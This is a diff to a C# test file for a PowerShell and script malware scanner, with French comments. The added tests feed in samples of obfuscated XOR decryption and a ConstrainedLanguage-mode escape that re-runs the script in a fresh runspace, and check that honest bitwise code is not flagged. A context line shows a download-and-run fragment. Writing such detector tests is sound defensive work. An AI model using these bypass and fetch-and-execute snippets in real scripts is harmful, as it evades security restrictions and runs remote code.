@@ -177,6 +177,27 @@ internal static class ScriptBrainTests
                          "$Kilde.open('GET', (Tyre '" + Stride(url + "k.bin") + "'), $false)\r\n$Kilde.send()\r\n& ($Bevis) $Kilde.responseText\r\n";
         Caught("PowerShell aux mots noyés (Substring)", forLoop, "Faktura.ps1");
 
+        // 9 bis. PowerShell qui se relance hors de ses limites, ou qui recompose l'opération servant à déchiffrer (labo du 29/12, n° 36).
+        string[] disguised =
+        {
+            "function dec($a,$b){[Byte]((-bnot($a-band$b))-band(-bnot((-bnot$a)-band(-bnot$b))))}", "$x = ($o[$i] -bor $k) - ($o[$i] -band $k)",
+            "$x = ($n + $m) - 2 * ($n -band $m)", "$r = (($p -band (-bnot $q)) -bor ((-bnot $p) -band $q)) -band 0xFF", "[int]$z=($u -bor $v) `\n -band -bnot ($u -band $v)"
+        };
+        string[] honest =
+        {
+            "$reseau = $ip -band $masque; $fin = $ip -bor (-bnot $masque)", "$v = ($a -band 0xF0) -bor ($b -band 0x0F)", "if (($droits -band $voulu) -eq $voulu) { $ok = $true }",
+            "$bits = $drapeaux -band (-bnot $retire) -bor $ajoute", "$t = ($largeur + $marge) * 2 - ($bord + 1)", "$m = ($haut -shl 8) -bor $bas", "$c = $a -bxor $b", ""
+        };
+        truth("Déchiffrement déguisé : toutes les écritures reconnues", disguised.All(DisguisedXor.In), $"{disguised.Length} façons de l'écrire");
+        truth("Calculs honnêtes laissés tranquilles", !honest.Any(DisguisedXor.In), "masques de réseau, drapeaux, couleurs, écriture normale");
+        string breaks = S("if($ExecutionContext.SessionState.Lang", "uageMode -ne 'Full", "Language'){$r=[Management.Automation.Runspaces.RunspaceFactory]::Create", "Runspace();$r.Open();$p=$r.CreatePipeline();") +
+                        S("$p.Commands.Add", "Script((Get-", "Content -Path $MyInvo", "cation.MyCommand.Path -Raw));$p.Invoke();return};\r\n");
+        var freed = ScriptBrain.Examine(breaks + disguised[0] + "\r\n", ".ps1").Finding;
+        truth("PowerShell qui se relance hors de ses limites", freed is { Score: >= 80 } && ScriptBrain.Examine(breaks, ".ps1").Finding is { Score: >= 50 and < 80 } &&
+              ScriptBrain.Examine(disguised[0] + "\r\n", ".ps1").Finding is { Score: >= 50 and < 80 }, $"{freed?.Name} {freed?.Score}/100");
+        truth("PowerShell qui regarde ses limites et s'arrête : laissé tranquille",
+              ScriptBrain.Examine(S("if ($ExecutionContext.SessionState.Lang", "uageMode -ne 'Full", "Language') { Write-Warning 'Mode limité'; return }\r\nGet-ChildItem $HOME\r\n"), ".ps1").Finding is null, "aucun avis");
+
         // 10. HTA qui transporte un gros contenu encodé (illisible, comme une charge chiffrée), le décode, l'enregistre puis le lance.
         var noise = new byte[13_000];
         new Random(7).NextBytes(noise);
